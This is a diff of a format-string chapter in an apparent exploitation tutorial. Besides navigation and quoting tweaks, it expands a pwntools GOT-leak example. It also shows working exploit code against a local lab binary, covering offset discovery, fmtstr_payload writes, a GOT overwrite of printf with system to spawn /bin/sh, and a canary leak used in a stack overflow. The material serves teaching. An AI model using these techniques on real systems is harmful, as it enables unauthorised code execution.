@@ -36,7 +36,7 @@
     <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
       <label class="nav-filter-label" for="nav-filter">Find a page</label>
       <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
-      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span></a><a class="nav-link active" href="format-string.html" aria-current="page"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span><small>Chapter 1</small></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span><small>Chapter 2</small></a><a class="nav-link active" href="format-string.html" aria-current="page"><span>Format strings</span><small>Chapter 3</small></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span><small>Chapter 4</small></a><a class="nav-link" href="advanced.html"><span>SROP &amp; seccomp</span><small>Chapter 5</small></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span><small>Practice</small></a><a class="nav-link" href="capstone.html"><span>Capstone: stripped PIE</span><small>Capstone</small></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
       <div class="sidebar-note"><strong>Stuck on a crash?</strong><br>Open the chapter, inspect the target, then ask for a hint.</div>
     </aside>
     <main class="content" id="content">
@@ -51,7 +51,7 @@
       <article class="markdown-body">
 <h2 id="31-root-cause">3.1 Root cause<a class="headerlink" href="#31-root-cause" title="Permanent link">&para;</a></h2>
 <p>A format function expects a trusted format string plus a variable number of arguments:</p>
-<div class="highlight"><pre><span></span><code><span class="n">printf</span><span class="p">(</span><span class="s">&quot;%s: %d</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">score</span><span class="p">);</span>
+<div class="highlight"><pre><span></span><code><span class="n">printf</span><span class="p">(</span><span class="s">"%s: %d</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">score</span><span class="p">);</span>
 </code></pre></div>
 
 <p>The vulnerable form passes attacker input as the format itself:</p>
@@ -117,14 +117,14 @@
 <p><code>%7$p</code> selects the seventh variadic argument rather than consuming directives sequentially. On x86-64 SysV, early variadic words come from registers and later words from the stack. A buffer located on the stack eventually appears in that sequence.</p>
 <p>Discover the offset rather than memorizing it:</p>
 <div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
-<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">&#39;./labs/bin/format&#39;</span><span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Enter a format string:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;|&#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span>
-    <span class="sa">f</span><span class="s1">&#39;%</span><span class="si">{</span><span class="n">i</span><span class="si">}</span><span class="s1">$p&#39;</span><span class="o">.</span><span class="n">encode</span><span class="p">()</span> <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="mi">20</span><span class="p">)))</span>
-<span class="nb">print</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;latin-1&#39;</span><span class="p">))</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">'./labs/bin/format'</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Enter a format string:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'|'</span><span class="o">.</span><span class="n">join</span><span class="p">(</span>
+    <span class="sa">f</span><span class="s1">'%</span><span class="si">{</span><span class="n">i</span><span class="si">}</span><span class="s1">$p'</span><span class="o">.</span><span class="n">encode</span><span class="p">()</span> <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="mi">20</span><span class="p">)))</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">'latin-1'</span><span class="p">))</span>
 </code></pre></div>
 
 <p>The lab limits input to 127 bytes, so query in smaller groups if needed. In a normal terminal:</p>
-<div class="highlight"><pre><span></span><code><span class="nb">printf</span><span class="w"> </span><span class="s1">&#39;AAAA.%6$p.%7$p.%8$p.%9$p\n&#39;</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>./labs/bin/format
+<div class="highlight"><pre><span></span><code><span class="nb">printf</span><span class="w"> </span><span class="s1">'AAAA.%6$p.%7$p.%8$p.%9$p\n'</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>./labs/bin/format
 </code></pre></div>
 
 <p>Look for <code>0x41414141</code> or a fragment of your marker. The index at which the input buffer appears is the <strong>format offset</strong> used by <code>fmtstr_payload</code>. It depends on the calling function and compiler layout, not on ASLR.</p>
@@ -156,16 +156,16 @@ telescope $rsp 40
 <p>Build without PIE so <code>target</code> has a fixed address. The complete solver is <code>labs/exploits/format.py</code>; its essential code is:</p>
 <div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
 
-<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./labs/bin/format&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./labs/bin/format'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
 <span class="n">offset</span> <span class="o">=</span> <span class="mi">6</span>  <span class="c1"># Verify for your build; override the lab with OFFSET=N.</span>
 <span class="n">payload</span> <span class="o">=</span> <span class="n">fmtstr_payload</span><span class="p">(</span>
     <span class="n">offset</span><span class="p">,</span>
     <span class="p">{</span><span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">target</span><span class="p">:</span> <span class="mh">0x1337</span><span class="p">},</span>
-    <span class="n">write_size</span><span class="o">=</span><span class="s1">&#39;short&#39;</span><span class="p">,</span>
+    <span class="n">write_size</span><span class="o">=</span><span class="s1">'short'</span><span class="p">,</span>
 <span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Enter a format string:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
-<span class="nb">print</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;latin-1&#39;</span><span class="p">))</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Enter a format string:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">'latin-1'</span><span class="p">))</span>
 </code></pre></div>
 
 <p>The write dictionary means “make the machine word at <code>target</code> equal <code>0x1337</code>.” <code>write_size='short'</code> lets pwntools use <code>%hn</code> writes and avoids printing billions of characters for large values. The exploit succeeds when the program prints <code>FORMAT_OK</code>.</p>
@@ -177,12 +177,12 @@ telescope $rsp 40
 <h2 id="34-discovering-the-offset-automatically">3.4 Discovering the offset automatically<a class="headerlink" href="#34-discovering-the-offset-automatically" title="Permanent link">&para;</a></h2>
 <p><code>FmtStr</code> repeatedly sends payloads through a callback and infers the offset from responses. It is useful when manual marker searches are awkward, but each probe must use a fresh process/connection if the target exits.</p>
 <div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
-<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./labs/bin/format&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./labs/bin/format'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 
 
 <span class="k">def</span><span class="w"> </span><span class="nf">execute_fmt</span><span class="p">(</span><span class="n">payload</span><span class="p">):</span>
     <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
-    <span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Enter a format string:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+    <span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Enter a format string:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
     <span class="n">data</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">1</span><span class="p">)</span>
     <span class="n">io</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
     <span class="k">return</span> <span class="n">data</span>
@@ -193,14 +193,28 @@ telescope $rsp 40
 
 <p>For a remote forking service, the callback opens and closes one connection per probe. Do not run automated probing against a single non-forking process whose state must be preserved.</p>
 <h2 id="35-arbitrary-reads">3.5 Arbitrary reads<a class="headerlink" href="#35-arbitrary-reads" title="Permanent link">&para;</a></h2>
-<p>An appended address plus <code>%s</code> reads memory at that address:</p>
-<div class="highlight"><pre><span></span><code><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;%7$s.END&#39;</span>
-<span class="n">payload</span> <span class="o">=</span> <span class="n">payload</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">16</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
-<span class="n">data</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;.END&#39;</span><span class="p">,</span> <span class="n">drop</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+<p>An appended address plus <code>%s</code> reads memory at that address. If marker discovery shows that the buffer starts at positional argument <code>N</code>, and an appended address starts <code>A</code> bytes into that buffer, its argument index is:</p>
+<div class="highlight"><pre><span></span><code>index = N + A / word_size
 </code></pre></div>
 
-<p>The exact <code>%7$s</code> index and 16-byte padding are illustrative. Calculate them from the buffer's discovered format offset and alignment. A robust pwntools pattern is <code>fmtstr_payload</code> for writes and <code>MemLeak</code>/<code>leak_remote</code> style callbacks for repeated reads where supported.</p>
+<p><code>A</code> includes both the format directives and their padding, and must be aligned to the word size. On this 64-bit lab with the usual discovered offset <code>N=6</code>, placing the address 16 bytes into the buffer therefore selects <code>%8$s</code>:</p>
+<div class="highlight"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./labs/bin/format'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
+<span class="n">offset</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">args</span><span class="o">.</span><span class="n">OFFSET</span> <span class="ow">or</span> <span class="mi">6</span><span class="p">)</span>
+<span class="n">address_offset</span> <span class="o">=</span> <span class="mi">16</span>
+<span class="n">index</span> <span class="o">=</span> <span class="n">offset</span> <span class="o">+</span> <span class="n">address_offset</span> <span class="o">//</span> <span class="n">context</span><span class="o">.</span><span class="n">bytes</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">f</span><span class="s1">'%</span><span class="si">{</span><span class="n">index</span><span class="si">}</span><span class="s1">$s.END'</span><span class="o">.</span><span class="n">encode</span><span class="p">()</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">payload</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="n">address_offset</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'A'</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">puts</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Enter a format string:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">leak</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">'.END'</span><span class="p">,</span> <span class="n">drop</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+<span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s1">'puts: </span><span class="si">{</span><span class="n">u64</span><span class="p">(</span><span class="n">leak</span><span class="p">[:</span><span class="mi">8</span><span class="p">]</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span><span class="w"> </span><span class="nb">bytes</span><span class="p">(</span><span class="mi">1</span><span class="p">)))</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">'</span><span class="p">)</span>
+</code></pre></div>
+
+<p>Here the eight-byte format <code>%8$s.END</code> plus eight padding bytes puts the GOT address at byte offset 16. The lab's initial <code>puts</code> call has already resolved that GOT entry under lazy binding, so <code>%s</code> prints the resolved libc bytes up to the first NUL. <code>u64</code> restores a pointer value from those little-endian bytes; fewer than eight leaked bytes are zero-extended. Recheck <code>offset</code> if the compiled stack layout differs.</p>
+<p>For repeated reads, pass a callback implementing this send/receive transaction to pwntools' <code>MemLeak</code>; it must return bytes for the requested address while keeping the target alive. The direct example above does not need a separate leak helper.</p>
 <p>C-string semantics matter:</p>
 <ul>
 <li><code>%s</code> stops at NUL, so pointer leaks are often truncated.</li>
@@ -227,9 +241,9 @@ writes:
 <span class="c1"># printf(attacker_controlled_string) call.</span>
 <span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">puts_leak</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">puts</span>
 <span class="n">writes</span> <span class="o">=</span> <span class="p">{</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="o">.</span><span class="n">printf</span><span class="p">:</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">system</span><span class="p">}</span>
-<span class="n">payload</span> <span class="o">=</span> <span class="n">fmtstr_payload</span><span class="p">(</span><span class="n">offset</span><span class="p">,</span> <span class="n">writes</span><span class="p">,</span> <span class="n">write_size</span><span class="o">=</span><span class="s1">&#39;short&#39;</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">fmtstr_payload</span><span class="p">(</span><span class="n">offset</span><span class="p">,</span> <span class="n">writes</span><span class="p">,</span> <span class="n">write_size</span><span class="o">=</span><span class="s1">'short'</span><span class="p">)</span>
 <span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh&#39;</span><span class="p">)</span>  <span class="c1"># If reached as printf(&#39;/bin/sh&#39;), becomes system(&#39;/bin/sh&#39;).</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">'/bin/sh'</span><span class="p">)</span>  <span class="c1"># If reached as printf('/bin/sh'), becomes system('/bin/sh').</span>
 </code></pre></div>
 
 <p>This pattern works only if:</p>
@@ -250,16 +264,16 @@ writes:
 </code></pre></div>
 
 <p>The solver sends <code>%N$p</code>, parses the canary, then places it at offset 40 in the overflow:</p>
-<div class="highlight"><pre><span></span><code><span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Leak stage:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;%11$p&#39;</span><span class="p">)</span>  <span class="c1"># Verify N for your build.</span>
+<div class="highlight"><pre><span></span><code><span class="n">io</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Leak stage:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'%11$p'</span><span class="p">)</span>  <span class="c1"># Verify N for your build.</span>
 <span class="n">canary</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">recvline</span><span class="p">(),</span> <span class="mi">16</span><span class="p">)</span>
 <span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">(</span>
-    <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>
+    <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">40</span><span class="p">,</span>
     <span class="n">canary</span><span class="p">,</span>
-    <span class="sa">b</span><span class="s1">&#39;B&#39;</span> <span class="o">*</span> <span class="mi">8</span><span class="p">,</span>
+    <span class="sa">b</span><span class="s1">'B'</span> <span class="o">*</span> <span class="mi">8</span><span class="p">,</span>
     <span class="n">ret</span><span class="p">,</span>
     <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">win</span><span class="p">,</span>
 <span class="p">)</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Overflow stage:</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'Overflow stage:</span><span class="se">\n</span><span class="s1">'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
 </code></pre></div>
 
 <p>The canary normally ends in a zero byte on little-endian systems. <code>flat</code>/<code>p64</code> preserves all eight bytes, including NUL. Printing it as a pointer does not reveal the terminating NUL, but that byte is already known to be zero.</p>
